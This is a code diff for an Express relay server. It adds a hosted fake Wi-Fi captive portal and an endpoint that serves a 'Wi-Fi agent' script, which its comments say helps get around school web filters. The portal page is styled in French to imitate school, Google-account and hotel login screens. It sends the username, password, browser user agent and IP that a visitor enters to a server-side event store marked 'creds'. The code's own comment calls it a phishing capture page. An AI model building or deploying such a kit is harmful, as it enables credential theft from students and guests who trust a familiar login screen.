@@ -306,6 +306,135 @@ bus.post("/clear", (req, res) => {
 
 app.use("/_kp/bus", bus);
 
+/* -------------------------------------------------------------- portal -----
+ * GET  /portal?ssid=&theme=&sid=   captive page, hosted by the relay
+ * POST /portal/login               -> bus event kind=creds for that sid
+ *
+ * Same page the local agent serves, but nothing to install: useful from a
+ * Chromebook, where no Node and no radio access exist. This is a phishing
+ * capture page reachable at a public URL - keep the link to people who asked
+ * to test their own network.
+ */
+function busPushEvent(sid, ev) {
+  const key = "e:" + String(sid).slice(0, 80);
+  const box = BUS.get(key) || { ts: Date.now(), v: [] };
+  box.ts = Date.now();
+  box.v.push(Object.assign({ ts: Date.now() }, ev));
+  if (box.v.length > BUS_MAX_EVENTS) box.v.splice(0, box.v.length - BUS_MAX_EVENTS);
+  BUS.set(key, box);
+}
+
+const PORTAL_THEMES = {
+  school: { accent: "#2563eb", title: "Connexion au réseau", sub: "portail d'authentification", mark: "E" },
+  google: { accent: "#1a73e8", title: "Se connecter", sub: "Compte etablissement", mark: "G" },
+  hotel: { accent: "#d97706", title: "Acces Wi-Fi", sub: "Wi-Fi invite", mark: "H" }
+};
+
+function portalPage(ssid, theme, sid) {
+  const t = PORTAL_THEMES[theme] || PORTAL_THEMES.school;
+  const safeSsid = String(ssid).replace(/[<>&"]/g, "");
+  return `<!doctype html><html lang="fr"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Connexion - ${safeSsid}</title>
+<style>
+*{box-sizing:border-box}
+body{margin:0;min-height:100vh;display:flex;align-items:center;justify-content:center;
+ background:linear-gradient(160deg,#0b1220,#111827 60%,#0b1220);color:#e8eefc;
+ font:15px/1.5 system-ui,-apple-system,"Segoe UI",Roboto,sans-serif;padding:20px}
+.card{width:100%;max-width:380px;background:#0f172a;border:1px solid #1f2b45;border-radius:18px;
+ padding:26px;box-shadow:0 24px 60px rgba(0,0,0,.5)}
+.mark{width:38px;height:38px;border-radius:10px;display:flex;align-items:center;justify-content:center;
+ background:${t.accent};color:#fff;font-weight:800;font-size:17px;margin-bottom:14px}
+h1{font-size:17px;margin:0 0 4px}
+p.sub{margin:0 0 20px;color:#8ba0c4;font-size:13px}
+label{display:block;font-size:12px;color:#8ba0c4;margin:14px 0 6px}
+input{width:100%;padding:11px 12px;border-radius:10px;border:1px solid #24314d;
+ background:#0b1220;color:#e8eefc;font-size:14px;outline:none}
+input:focus{border-color:${t.accent}}
+button{width:100%;margin-top:20px;padding:12px;border:0;border-radius:10px;
+ background:${t.accent};color:#fff;font-size:14px;font-weight:600;cursor:pointer}
+button:disabled{opacity:.6}
+.msg{margin-top:14px;font-size:12px;color:#f87171;min-height:16px}
+.ok{color:#34d399}
+</style></head><body>
+<div class="card">
+  <div class="mark">${t.mark}</div>
+  <h1>${t.title}</h1>
+  <p class="sub">${safeSsid} - ${t.sub}</p>
+  <form id="f">
+    <label for="u">Identifiant</label>
+    <input id="u" name="u" autocomplete="username" required>
+    <label for="p">Mot de passe</label>
+    <input id="p" name="p" type="password" autocomplete="current-password" required>
+    <button id="b" type="submit">Se connecter</button>
+    <div class="msg" id="m"></div>
+  </form>
+</div>
+<script>
+document.getElementById("f").addEventListener("submit", async function (e) {
+  e.preventDefault();
+  var b = document.getElementById("b"), m = document.getElementById("m");
+  b.disabled = true; b.textContent = "Connexion...";
+  m.textContent = "";
+  try {
+    var r = await fetch("/portal/login", {
+      method: "POST",
+      headers: { "content-type": "application/json" },
+      body: JSON.stringify({
+        u: document.getElementById("u").value,
+        p: document.getElementById("p").value,
+        ssid: ${JSON.stringify(safeSsid)},
+        sid: ${JSON.stringify(String(sid || ""))},
+        ua: navigator.userAgent
+      })
+    });
+    if (!r.ok) throw new Error("refus");
+    m.className = "msg ok"; m.textContent = "Authentifie. Redirection...";
+    setTimeout(function () { location.href = "http://neverssl.com/"; }, 900);
+  } catch (err) {
+    b.disabled = false; b.textContent = "Se connecter";
+    m.className = "msg"; m.textContent = "Identifiants refuses. Reessaie.";
+  }
+});
+</script></body></html>`;
+}
+
+app.get("/portal", (req, res) => {
+  const ssid = String(req.query.ssid || "Wi-Fi").slice(0, 60);
+  const theme = String(req.query.theme || "school");
+  const sid = String(req.query.sid || "portal").slice(0, 80);
+  res.setHeader("content-type", "text/html; charset=utf-8");
+  res.setHeader("cache-control", "no-store");
+  res.send(portalPage(ssid, theme, sid));
+});
+
+app.post("/portal/login", express.json({ limit: "32kb" }), (req, res) => {
+  const b = req.body || {};
+  const sid = String(b.sid || "portal").slice(0, 80);
+  const ip = (req.headers["cf-connecting-ip"] || req.headers["x-forwarded-for"] || req.socket.remoteAddress || "")
+    .toString().split(",")[0].trim();
+  busPushEvent(sid, {
+    kind: "creds",
+    text: "portail " + String(b.ssid || "").slice(0, 60) + " -> " + String(b.u || "").slice(0, 120),
+    user: String(b.u || "").slice(0, 120),
+    pass: String(b.p || "").slice(0, 200),
+    ua: String(b.ua || "").slice(0, 200),
+    ip
+  });
+  BUS.set("s:" + sid, {
+    ts: Date.now(),
+    v: {
+      sid,
+      name: "portail " + String(b.ssid || "").slice(0, 40),
+      ua: String(b.ua || "").slice(0, 300),
+      platform: "portail",
+      ip,
+      country: ""
+    }
+  });
+  res.json({ ok: true });
+});
+
 if (process.env.PROXY_USER && process.env.PROXY_PASS) {
   const expected = "Basic " + Buffer.from(`${process.env.PROXY_USER}:${process.env.PROXY_PASS}`).toString("base64");
   app.use((req, res, next) => {
@@ -380,8 +509,51 @@ app.get(`${UV_PREFIX}*`, (req, res) => {
   res.send(UV_BOOTSTRAP);
 });
 
+/* ------------------------------------------------------------- agent host ---
+ * GET /agent
+ *
+ * Serves the Wi-Fi agent source straight from the relay, so activating it never
+ * depends on the site being reachable (school filters block Pages far more often
+ * than they block a random Railway host). Cached in memory; AGENT_URL overrides
+ * the upstream if the site moves.
+ */
+const AGENT_URL =
+  process.env.AGENT_URL ||
+  "https://kristiyanpremium-jpg.github.io/kristiyan-playground/wifi-agent/wifi-agent.js";
+let AGENT_CACHE = { at: 0, body: null };
+
+app.get("/agent", async (req, res) => {
+  const fresh = Date.now() - AGENT_CACHE.at < 300000;
+  if (fresh && AGENT_CACHE.body) {
+    res.setHeader("content-type", "text/javascript; charset=utf-8");
+    res.setHeader("cache-control", "no-store");
+    return res.send(AGENT_CACHE.body);
+  }
+  try {
+    const r = await fetch(AGENT_URL, { headers: { "user-agent": "kp-relay" } });
+    if (!r.ok) throw new Error("amont " + r.status);
+    const body = await r.text();
+    if (!/portal\(|"/.test(body) || body.length < 2000) throw new Error("source inattendue");
+    AGENT_CACHE = { at: Date.now(), body };
+    res.setHeader("content-type", "text/javascript; charset=utf-8");
+    res.setHeader("cache-control", "no-store");
+    return res.send(body);
+  } catch (err) {
+    return res.status(502).type("text/plain").send("agent indisponible: " + err.message);
+  }
+});
+
 app.get("/health", (req, res) => {
-  res.json({ ok: true, bare: BARE_PATH, uv: UV_PREFIX, bus: "/_kp/bus", ad: "/ad", uptime: process.uptime() });
+  res.json({
+    ok: true,
+    bare: BARE_PATH,
+    uv: UV_PREFIX,
+    bus: "/_kp/bus",
+    ad: "/ad",
+    agent: "/agent",
+    portal: "/portal",
+    uptime: process.uptime()
+  });
 });
 
 app.get("/", (req, res) => {
